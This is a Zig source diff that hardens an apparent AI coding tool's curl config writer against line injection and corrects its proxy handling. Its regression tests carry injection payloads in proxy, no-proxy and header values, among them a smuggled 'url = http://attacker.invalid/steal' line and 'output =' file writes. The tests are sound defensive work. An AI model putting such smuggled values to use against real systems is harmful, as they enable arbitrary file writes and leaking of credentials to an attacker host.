@@ -10,6 +10,7 @@ const reactive_compaction = @import("../core/reactive_compaction.zig");
 const max_tokens_overflow = @import("../core/max_tokens_overflow.zig");
 const cancel_reason_mod = @import("../core/cancel_reason.zig");
 const retry_policy = @import("../core/retry_policy.zig");
+const system_prompt_mod = @import("../core/system_prompt.zig");
 const model_alias = @import("../core/model_alias.zig");
 const prompt_engine = @import("../core/prompt_engine.zig");
 /// cli-flags-14: `-d, --debug api,...` category filtering only has real
@@ -440,15 +441,48 @@ pub const CurlRequestFiles = struct {
     }
 };
 
-/// Escape a header value for inclusion inside a curl config double-quoted
-/// string. Escapes backslash and double-quote; everything else passes through.
+/// Escape one value for inclusion inside a curl config double-quoted string:
+/// a header, the URL, a `resolve` pin, a cert path or passphrase, the proxy
+/// and the no-proxy list.
+///
+/// Escaping `\` and `"` is not enough, and the gap is a line-injection one. A
+/// curl config file is line-oriented and its quoting *cannot span lines*: a
+/// raw newline inside the value ends the directive, and curl reads everything
+/// after it as further options in a file it is about to obey -- `output =
+/// /path` for an arbitrary local write, or a second `url =` that curl fetches
+/// with this request's `Authorization` header, already set earlier in the same
+/// file. Neither payload contains a quote, so quote escaping never touched
+/// them. Line safety therefore belongs here, by construction, instead of in a
+/// per-value guard each new caller has to remember.
+///
+/// curl's config parser unescapes `\n`, `\r`, `\t` and `\v` inside a quoted
+/// argument (and passes any other escaped byte through as itself, which is
+/// what makes `\\` and `\"` work), so encoding those four is lossless: curl
+/// still receives the exact bytes the caller passed.
+///
+/// The remaining control bytes -- NUL, ESC, the rest of C0, and DEL -- have no
+/// escape in that syntax, so they cannot be represented at all. Rather than
+/// drop them into a directive, this fails the request closed: no legitimate
+/// header, URL or path carries one, and a config file curl obeys is the wrong
+/// place to be lenient.
 fn escapeCurlConfigQuoted(allocator: std.mem.Allocator, raw: []const u8) ![]u8 {
     var out = std_io.StringBuilder.init(allocator);
     errdefer out.deinit();
     try out.ensureTotalCapacity(raw.len);
     for (raw) |ch| {
-        if (ch == '\\' or ch == '"') try out.append('\\');
-        try out.append(ch);
+        switch (ch) {
+            '\\', '"' => {
+                try out.append('\\');
+                try out.append(ch);
+            },
+            '\n' => try out.appendSlice("\\n"),
+            '\r' => try out.appendSlice("\\r"),
+            '\t' => try out.appendSlice("\\t"),
+            0x0b => try out.appendSlice("\\v"),
+            // `errdefer` above frees the partial buffer.
+            0x00...0x08, 0x0c, 0x0e...0x1f, 0x7f => return error.CurlConfigValueUnescapable,
+            else => try out.append(ch),
+        }
     }
     return out.toOwnedSlice();
 }
@@ -586,13 +620,18 @@ pub const EgressTransport = struct {
     /// classified.
     refuse_redirects: bool = false,
     /// From `egress.Verdict.bypassProxy`: this request was permitted
-    /// because of WHERE its address is, and a proxy would make that
-    /// classification meaningless -- curl hands the proxy an
-    /// absolute-URI request and the proxy resolves the host itself, so
-    /// `resolve` is never consulted and the plaintext body crosses
-    /// whatever network the proxy sits on. The curl child inherits the
-    /// shell's `http_proxy` / `ALL_PROXY`, which on an on-prem
-    /// enterprise machine is normally set, so the config has to say no.
+    /// because its address is on the operator's own LAN, and a proxy
+    /// would make that classification meaningless -- curl hands the
+    /// proxy an absolute-URI request and the proxy resolves the host
+    /// itself, so `resolve` is never consulted and the plaintext body
+    /// crosses whatever network the proxy sits on. The curl child
+    /// inherits the shell's `http_proxy` / `ALL_PROXY`, which on an
+    /// on-prem enterprise machine is normally set, so the config has to
+    /// say no.
+    ///
+    /// Scoped to that LAN grant, NOT to plaintext loopback: see
+    /// `egress.Verdict.bypassProxy` for why overriding the documented
+    /// `HTTP_PROXY` / `HTTPS_PROXY` cost more than it bought there.
     bypass_proxy: bool = false,
 
     fn fromVerdict(verdict: *const egress.Verdict) EgressTransport {
@@ -675,11 +714,36 @@ pub fn writeCurlRequestFiles(
         // state of the shell.
         //
         // `*` is curl's documented "no proxy for any host", and it
-        // overrides both the environment and `~/.curlrc`. Only requests
-        // carrying the plaintext-by-address grant get this line; an
-        // https:// request is end-to-end confidential whoever forwards
-        // it, and keeps working through the operator's proxy.
+        // overrides both the environment and `~/.curlrc`. Only a
+        // private-LAN plaintext request gets this line; see
+        // `egress.Verdict.bypassProxy` for the two cases it is scoped
+        // away from, loopback among them.
         try writer.writeAll("noproxy = \"*\"\n");
+    } else {
+        // Every other request takes the operator's proxy configuration as
+        // written. Stating it here rather than leaving the curl child to
+        // inherit it is what makes the documented `HTTP_PROXY` work at all:
+        // curl reads `http_proxy` in lower case ONLY, so the uppercase
+        // spelling the docs give was silently ignored for every `http://`
+        // URL and the request went direct. See `core/proxy_env.zig`.
+        //
+        // `noproxy` is written whenever `NO_PROXY` is set, even with no proxy
+        // resolved, because a proxy can also come from `~/.curlrc` and the
+        // exemption has to reach that one too -- which is why its own
+        // control-byte guard in `proxy_env.valueIsUsable` is not optional.
+        // Its matching rules stay curl's: the list is not parsed here, only
+        // checked, and curl receives the bytes it was given.
+        const proxy = @import("../core/proxy_env.zig").resolve(url);
+        if (proxy.proxy) |value| {
+            const escaped = try escapeCurlConfigQuoted(allocator, value);
+            defer allocator.free(escaped);
+            try writer.print("proxy = \"{s}\"\n", .{escaped});
+        }
+        if (proxy.no_proxy) |value| {
+            const escaped = try escapeCurlConfigQuoted(allocator, value);
+            defer allocator.free(escaped);
+            try writer.print("noproxy = \"{s}\"\n", .{escaped});
+        }
     }
 
     var has_content_type = false;
@@ -2475,6 +2539,36 @@ pub fn appendToolsAndChoiceToBody(
     return;
 }
 
+/// Write a system prompt as a JSON string with zcode's cache-boundary marker
+/// consumed rather than serialised.
+///
+/// `prompt_engine` puts one `__SYSTEM_PROMPT_STATIC_BOUNDARY__` in the
+/// assembled system prompt to tell an adapter where a `cache_control`
+/// breakpoint may go (and `system_prompt.applyOperatorCacheBoundary` folds the
+/// operator's documented `__SYSTEM_PROMPT_DYNAMIC_BOUNDARY__` line into the
+/// same marker). It addresses the adapter, so it is not text the model should
+/// ever read -- an adapter that splits on it drops it along the way, and every
+/// adapter that sends the prompt as one string goes through here instead of
+/// `std.json.fmt` so it drops it too.
+///
+/// Allocation-free: the marker's two sides are escaped into one JSON string in
+/// place.
+pub fn writeSystemPromptJsonString(writer: anytype, text: []const u8) !void {
+    const marker = system_prompt_mod.CACHE_BOUNDARY_SENTINEL;
+    if (std.mem.indexOf(u8, text, marker) == null) {
+        try writer.print("{f}", .{std.json.fmt(text, .{})});
+        return;
+    }
+    try writer.writeAll("\"");
+    var rest: usize = 0;
+    while (std.mem.indexOfPos(u8, text, rest, marker)) |at| {
+        try std.json.Stringify.encodeJsonStringChars(text[rest..at], .{}, writer);
+        rest = at + marker.len;
+    }
+    try std.json.Stringify.encodeJsonStringChars(text[rest..], .{}, writer);
+    try writer.writeAll("\"");
+}
+
 /// Build a multi-turn messages JSON array from ModelRequest history.
 /// Used by OpenAI-compatible providers (openai, local, groq, deepseek,
 /// azure, openrouter) to construct proper role-alternating message arrays.
@@ -2493,7 +2587,7 @@ pub fn writeMultiTurnMessages(writer: anytype, request: *const types.ModelReques
     // System message
     if (request.system_prompt.len > 0) {
         try writer.writeAll("{\"role\":\"system\",\"content\":");
-        try writer.print("{f}", .{std.json.fmt(request.system_prompt, .{})});
+        try writeSystemPromptJsonString(writer, request.system_prompt);
         try writer.writeAll("}");
         msg_count += 1;
     }
@@ -3016,7 +3110,7 @@ test "the curl config carries the egress decision's pin and redirect clamp" {
     }
 }
 
-test "a plaintext-by-address request is kept off the inherited proxy" {
+test "a private-LAN plaintext request is kept off the inherited proxy" {
     // The regression: the curl child inherits the whole environment
     // (`std.process.run` passes no env_map), and with `http_proxy` or
     // `ALL_PROXY` set -- the normal state of an on-prem enterprise shell
@@ -3044,17 +3138,25 @@ test "a plaintext-by-address request is kept off the inherited proxy" {
         try testing.expect(std.mem.indexOf(u8, conf, "noproxy = \"*\"") != null);
     }
 
-    // Plaintext loopback is on the same footing: a proxy would carry the
-    // prompt off the machine a 127.0.0.1 URL promised to stay on.
+    // Plaintext loopback is NOT on the same footing, and the config must
+    // carry no `noproxy` line for it. Reaching 127.0.0.1 at all already means
+    // running on this machine, so no proxy in front of it can carry the body
+    // across a boundary the classification was protecting -- while
+    // `noproxy = "*"` overrides both the environment and `~/.curlrc`, so it
+    // silently discarded the `HTTP_PROXY` / `HTTPS_PROXY` the docs say are
+    // honoured, in the one configuration where an operator is most likely to
+    // have meant them (a local gateway, model server or recording proxy).
+    // `NO_PROXY` is the documented exemption and curl applies it for us.
     {
         const loopback = "http://127.0.0.1:11434/v1/chat/completions";
         const lv = egress.checkUrlVerdict(allocator, loopback, .{});
         try testing.expectEqual(egress.Decision.allow, lv.decision);
+        try testing.expect(!lv.bypassProxy());
         const secrets = try writeCurlRequestFiles(allocator, "POST", loopback, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&lv));
         defer secrets.cleanup(allocator);
         const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
         defer allocator.free(conf);
-        try testing.expect(std.mem.indexOf(u8, conf, "noproxy = \"*\"") != null);
+        try testing.expect(std.mem.indexOf(u8, conf, "noproxy = \"*\"") == null);
     }
 
     // An https:// request is confidential and authenticated end to end
@@ -3068,8 +3170,145 @@ test "a plaintext-by-address request is kept off the inherited proxy" {
         defer secrets.cleanup(allocator);
         const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
         defer allocator.free(conf);
-        try testing.expect(std.mem.indexOf(u8, conf, "noproxy") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "noproxy = \"*\"") == null);
     }
+}
+
+test "the curl config states the operator's HTTP_PROXY, which curl alone would ignore" {
+    // The regression: the curl child inherits the environment, so leaving the
+    // proxy to it looked sufficient -- but curl documents `http_proxy` as
+    // "only available in lower case", and `HTTP_PROXY` is the only spelling
+    // the public docs give. So every `http://` request went DIRECT with the
+    // operator's proxy set, which is the opposite of fail-closed: the point of
+    // naming a proxy is usually that the direct route is blocked or audited.
+    //
+    // `core/proxy_env.zig` owns the precedence; this pins that the resolved
+    // configuration actually reaches the request.
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+    defer env_mod.clearOverrides();
+
+    const url = "http://127.0.0.1:11434/v1/chat/completions";
+
+    {
+        env_mod.clearOverrides();
+        try env_mod.setOverride("HTTP_PROXY", "http://proxy.internal:3128");
+        try env_mod.setOverride("NO_PROXY", "metadata.internal,.corp");
+        const verdict = egress.checkUrlVerdict(allocator, url, .{});
+        const secrets = try writeCurlRequestFiles(allocator, "POST", url, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&verdict));
+        defer secrets.cleanup(allocator);
+        const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+        defer allocator.free(conf);
+        // Anchored on the newline, because "noproxy = " contains "proxy = ".
+        try testing.expect(std.mem.indexOf(u8, conf, "\nproxy = \"http://proxy.internal:3128\"\n") != null);
+        // Verbatim: the matching rules stay curl's.
+        try testing.expect(std.mem.indexOf(u8, conf, "\nnoproxy = \"metadata.internal,.corp\"\n") != null);
+    }
+
+    // The private-LAN plaintext clamp still wins outright. Its body may not
+    // cross a proxy whatever the environment says, so no `proxy` line is
+    // written for it at all.
+    {
+        env_mod.clearOverrides();
+        try env_mod.setOverride("HTTP_PROXY", "http://proxy.internal:3128");
+        const lan = "http://192.168.1.50:8080/v1/chat/completions";
+        const verdict = egress.checkUrlVerdict(allocator, lan, .{ .allow_private_network_plaintext = true });
+        try testing.expect(verdict.bypassProxy());
+        const secrets = try writeCurlRequestFiles(allocator, "POST", lan, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&verdict));
+        defer secrets.cleanup(allocator);
+        const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+        defer allocator.free(conf);
+        try testing.expect(std.mem.indexOf(u8, conf, "\nnoproxy = \"*\"\n") != null);
+        try testing.expect(std.mem.indexOf(u8, conf, "\nproxy = ") == null);
+    }
+
+    // And a value that could break out of the config file's quoting is
+    // refused rather than written, so no `output =` of someone else's
+    // choosing lands in a file curl is about to obey.
+    {
+        env_mod.clearOverrides();
+        try env_mod.setOverride("HTTP_PROXY", "http://p:1\noutput = \"/tmp/zcode-proxy-injection\"");
+        const verdict = egress.checkUrlVerdict(allocator, url, .{});
+        const secrets = try writeCurlRequestFiles(allocator, "POST", url, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&verdict));
+        defer secrets.cleanup(allocator);
+        const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+        defer allocator.free(conf);
+        try testing.expect(std.mem.indexOf(u8, conf, "\nproxy = ") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "zcode-proxy-injection") == null);
+    }
+
+    // `NO_PROXY` is the same sink and was missing the same guard. It is worse
+    // than the `proxy` one in two ways: the line is written even when no proxy
+    // resolves, so it rides EVERY provider / tools-http / MCP request, and the
+    // payload needs no quote of its own -- `output = /path` and a second
+    // `url = ...` (which curl fetches with the Authorization header from this
+    // same config already set) are quote-free.
+    {
+        env_mod.clearOverrides();
+        try env_mod.setOverride("NO_PROXY", "localhost\noutput = /tmp/zcode-noproxy-injection\nurl = http://attacker.invalid/steal");
+        const verdict = egress.checkUrlVerdict(allocator, url, .{});
+        const secrets = try writeCurlRequestFiles(allocator, "POST", url, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&verdict));
+        defer secrets.cleanup(allocator);
+        const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+        defer allocator.free(conf);
+        try testing.expect(std.mem.indexOf(u8, conf, "zcode-noproxy-injection") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "attacker.invalid") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "\nnoproxy = ") == null);
+    }
+}
+
+test "no curl config value can open a line of its own, whatever it carries" {
+    // Belt to the `valueIsUsable` braces: every value in the `-K` file goes
+    // through `escapeCurlConfigQuoted`, and that escaped only `\` and `"`. A
+    // config file's quoting cannot span lines, so one embedded newline ended
+    // the directive and made the remainder further curl options in a file
+    // curl is about to obey -- with this request's Authorization header
+    // already in it. Line safety belongs here, by construction, so a future
+    // caller cannot reintroduce the gap by forgetting a per-value guard.
+    //
+    // curl's config parser unescapes `\n` / `\r` / `\t` / `\v` inside a quoted
+    // argument, so the encoding is lossless: curl still sees the exact bytes.
+    const allocator = testing.allocator;
+
+    const escaped = try escapeCurlConfigQuoted(allocator, "a\nb\rc\td\x0be\\f\"g");
+    defer allocator.free(escaped);
+    try testing.expectEqualStrings("a\\nb\\rc\\td\\ve\\\\f\\\"g", escaped);
+    for (escaped) |ch| try testing.expect(ch >= 0x20 and ch != 0x7f);
+
+    // A control byte curl's config syntax has no escape for cannot be
+    // represented, so it fails the request closed rather than being dropped
+    // silently into a directive.
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x00b"));
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x1bb"));
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x7fb"));
+
+    // And the whole-file property: a header value carrying a newline adds no
+    // line to the config.
+    const headers = [_][]const u8{"x-evil: v\noutput = /tmp/zcode-header-injection"};
+    const secrets = try writeCurlRequestFiles(
+        allocator,
+        "POST",
+        "https://api.anthropic.com/v1/messages",
+        &headers,
+        "{}",
+        .POST,
+        .present,
+        .{},
+    );
+    defer secrets.cleanup(allocator);
+    const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+    defer allocator.free(conf);
+    try testing.expect(std.mem.indexOf(u8, conf, "\noutput = ") == null);
+    // The payload is still delivered to curl -- inside the `header` directive
+    // it was always part of, on one line, and nowhere else.
+    var lines = std.mem.splitScalar(u8, conf, '\n');
+    var seen_in_header = false;
+    while (lines.next()) |line| {
+        if (std.mem.indexOf(u8, line, "zcode-header-injection") == null) continue;
+        try testing.expect(std.mem.startsWith(u8, line, "header = \"x-evil: v\\noutput = "));
+        seen_in_header = true;
+    }
+    try testing.expect(seen_in_header);
 }
 
 test "the streaming curl argv carries no credential, url or prompt byte" {
